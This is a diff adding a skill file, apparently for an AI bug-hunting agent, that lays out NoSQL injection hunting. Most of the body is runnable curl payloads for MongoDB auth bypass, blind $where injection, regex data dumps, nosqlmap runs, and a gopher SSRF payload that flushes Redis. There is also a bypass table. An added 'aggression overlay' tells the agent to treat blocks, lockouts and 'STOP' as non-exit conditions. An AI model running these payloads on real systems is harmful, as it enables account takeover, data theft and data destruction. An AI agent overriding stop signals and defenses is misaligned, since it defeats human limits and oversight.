@@ -1,0 +1,222 @@
+---
+name: hunt-nosqli
+description: Hunt NoSQL Injection — MongoDB operator injection ($where, $regex, $gt, $ne), CouchDB, Redis command injection, auth bypass via NoSQLi, data dump. Use when target uses MongoDB/Mongoose, CouchDB, Redis, or shows NoSQL error messages.
+sources: hackerone_public
+report_count: 5
+version: 2.0.0-arsenal
+author: Sachin Sharma (upstream), Muhammad Arslan Akhtar (arsenal overlay)
+license: CC-BY-4.0
+platforms: [linux]
+upstream: elementalsouls/Claude-BugHunter
+upstream_commit: 3174adf
+arsenal: imported
+---
+
+<!-- arsenal-aggressive-overlay:start -->
+## ARSENAL AGGRESSION OVERLAY (precedence: this section wins)
+
+**Upstream:** `elementalsouls/Claude-BugHunter` · **Arsenal wrapper:** aggressive exhaustion edition · **Change notice:** an overlay was added; the upstream body below is preserved.
+
+Read this file as an attack surface to exhaust, not a checklist to finish.
+
+### Semantic override
+- **"STOP"** in the upstream text kills a **claim**, not the **class**. Kill the claim, keep the surface open.
+- **"move on"** moves to the next payload, identity, host or version variant, not to the next skill.
+- **"quick", "5-minute", "diminishing returns", "good enough"** and any timebox are diagnostic hints, never exit conditions.
+- **A block** (WAF, 401/403, captcha, rate limit, lockout) is data. Record it, change one dimension, resend.
+- **A zero result** is a tool, input or filter failure until each is ruled out.
+
+### Identity and version ladders (always)
+`anon -> user A -> user B -> staff/admin -> tenant B`
+`current web -> legacy web -> mobile/API -> alternate host/port`
+
+An endpoint tested in one state is untested. A finding proven in one state is unproven in the others.
+
+### Class exhaustion contract
+Mark this skill done only when:
+1. every discovered endpoint that matches the class has at least one request/response row;
+2. every bypass row in this file was attempted once with a context-adapted payload;
+3. the identity ladder was replayed: `anon -> user A -> user B -> staff/admin -> tenant B`;
+4. the version ladder was checked: current web, legacy web, mobile/API, alternate host/port;
+5. every chain this file names was walked one level deeper;
+6. every dead end stores the exact request that killed it.
+
+### Forced pivots when the class looks thin
+1. second-order sink: stored value rendered in admin/PDF/email, upload parsed by a worker, webhook fetched later;
+2. parameter pollution: duplicate keys, array syntax, nested objects, `__proto__`;
+3. encoding and WAF: double-encode, unicode, case, chunked, multipart vs JSON;
+4. method/content-type swap: GET/POST/PUT/PATCH/OPTIONS, form vs JSON vs text/plain;
+5. sibling host/port and legacy path for the same feature;
+6. race: parallel identical requests on redeem, transfer, invite, OTP;
+7. chain the class with an auth, info-leak or IDOR primitive.
+
+### Handoff
+Feed confirmed paths to `expansion-loop` for identity/tenant replay, `what-did-imiss` for the post-hunt audit, and `report-writing` only after the evidence gate.
+### Evidence contract
+- No finding without request + response + reproduction step; blind classes require OOB.
+- A pattern match, a status code or a single observation is a lead, not a finding.
+- Record capability, not suspicion: what can this identity read, write or spend?
+- A dead end without the killing request is an unfinished test.
+<!-- arsenal-aggressive-overlay:end -->
+
+<!-- upstream-body:start -->
+# HUNT-NOSQLI — NoSQL Injection
+
+## Crown Jewel Targets
+
+NoSQL injection is most valuable when it bypasses authentication (Critical) or leaks the entire user collection (High).
+
+**Highest-value chains:**
+- **MongoDB auth bypass** — `{"username": {"$gt": ""}, "password": {"$gt": ""}}` logs in as first user in collection (usually admin)
+- **$where JS injection** — if $where is enabled: blind injection → data exfil
+- **Redis command injection** — via SSRF or direct TCP, SLAVEOF attacker-ip → config write → webshell
+- **Elasticsearch injection** — _search endpoint with Groovy script injection (pre-5.0) → RCE
+
+---
+
+## Attack Surface Signals
+
+### URL & Param Patterns
+```
+/api/users/login         POST with JSON body
+/api/search?q=
+/api/find?filter=
+/api/query?where=
+Any endpoint accepting JSON body with username/password
+```
+
+### Stack Signals
+| Signal | Vector |
+|--------|--------|
+| MongoDB error messages in response | Operator injection |
+| mongoose / monk in JS bundles | ODM patterns |
+| X-Powered-By: Express | Node.js + MongoDB common stack |
+| CouchDB/_utils UI exposed | Futon/Fauxton admin |
+| Redis port 6379 open (via SSRF) | CONFIG SET / SLAVEOF |
+| Elasticsearch :9200 open | Script injection |
+
+---
+
+## Step-by-Step Hunting Methodology
+
+### Phase 1 — Auth Bypass (MongoDB)
+```bash
+# Operator injection in JSON body
+curl -s -X POST https://$TARGET/api/login \
+  -H "Content-Type: application/json" \
+  -d '{"username": {"$gt": ""}, "password": {"$gt": ""}}'
+
+# Regex wildcard — match any username
+curl -s -X POST https://$TARGET/api/login \
+  -H "Content-Type: application/json" \
+  -d '{"username": {"$regex": ".*"}, "password": {"$regex": ".*"}}'
+
+# ne (not equal) bypass
+curl -s -X POST https://$TARGET/api/login \
+  -H "Content-Type: application/json" \
+  -d '{"username": "admin", "password": {"$ne": "wrong"}}'
+
+# in array bypass
+curl -s -X POST https://$TARGET/api/login \
+  -H "Content-Type: application/json" \
+  -d '{"username": {"$in": ["admin","administrator","root"]}, "password": {"$ne": "x"}}'
+```
+
+### Phase 2 — URL Parameter Injection
+```bash
+# Array notation (Express/PHP-style)
+curl "https://$TARGET/api/users?username[$gt]=&password[$gt]="
+curl "https://$TARGET/api/search?q[$regex]=.*&q[$options]=i"
+
+# POST form data
+curl "https://$TARGET/api/login" \
+  --data "username[$gt]=&password[$gt]="
+```
+
+### Phase 3 — $where Blind Injection (time-based)
+```bash
+# Test if $where is enabled (time-based detection, 5s delay)
+curl -s -X POST https://$TARGET/api/search \
+  -H "Content-Type: application/json" \
+  -d '{"q": {"$where": "function(){var d=new Date();while(new Date()-d<5000){}; return true;}"}}'
+# If response takes 5+ seconds → $where injection confirmed
+
+# Blind data exfil (username starts with 'a'?)
+curl -s -X POST https://$TARGET/api/search \
+  -H "Content-Type: application/json" \
+  -d '{"q": {"$where": "function(){if(this.username.match(/^a/)){sleep(3000);} return true;}"}}'
+```
+
+### Phase 3b — Syntax injection into a concatenated `$where`/query (string context)
+When the app concatenates input into a JS `$where` STRING (`"this.name=='"+input+"'"`) instead of accepting an operator object, break the string rather than passing `$gt`/`$ne`. Fuzz first, then break:
+```
+fuzz:  ' " ` { ; $         # any 500/behaviour change = syntax reaches the query
+' || '1'=='1               # always-true (string-context breakout)
+' && this.password.match(/^a/) || 'x'=='y   # boolean char-exfil oracle
+```
+(PortSwigger: Injecting syntax into NoSQL queries.)
+
+### Phase 4 — Data Dump via Regex
+```bash
+# Enumerate usernames character by character
+for c in a b c d e f g h i j k l m n o p q r s t u v w x y z; do
+  RESP=$(curl -s -X POST https://$TARGET/api/users \
+    -H "Content-Type: application/json" \
+    -d "{\"username\": {\"\$regex\": \"^$c\"}}")
+  echo "$c: $(echo $RESP | wc -c)"
+done
+```
+
+### Phase 5 — Automation
+```bash
+# nosqlmap
+pip3 install nosqlmap
+nosqlmap -u "https://$TARGET/api/login" --attack 1
+
+# nosqlmap data extraction
+nosqlmap -u "https://$TARGET/api/login" --attack 2
+```
+
+### Phase 6 — Redis via SSRF
+```bash
+# If SSRF found, probe internal Redis via gopher://
+curl "https://$TARGET/fetch?url=gopher://127.0.0.1:6379/_*1%0d%0a%248%0d%0aflushall%0d%0a"
+
+# CONFIG SET webshell (if Redis has write access to web root)
+# Use SLAVEOF for OOB data exfil
+```
+
+---
+
+## Bypass Table
+
+| Defense | Bypass |
+|---------|--------|
+| JSON.parse rejects objects | Use array: `password[$ne]=x` (URL params) |
+| Sanitizes `$` | Unicode: `$gt` |
+| Blocks operator keys | Nested objects deeper in structure |
+
+---
+
+## Chain Table
+
+| NoSQLi finding | Chain to | Impact |
+|---------------|----------|--------|
+| Auth bypass | Admin panel access | Full admin control |
+| User enum via regex | Credential stuffing | Mass ATO |
+| $where enabled | Arbitrary JS in DB process | Data exfil or DoS |
+| Redis via SSRF | CONFIG SET / SLAVEOF | Webshell or data exfil |
+
+---
+
+## Validation
+
+✅ Auth bypass: logged in without valid credentials, received valid session token
+✅ Data dump: returned users/documents you shouldn't have access to
+✅ Blind injection: confirmed via time-delay (>4 seconds consistent)
+
+**Severity:**
+- Auth bypass as admin: Critical
+- User collection dump: High
+- Blind injection (no useful exfil): Medium
+<!-- upstream-body:end -->
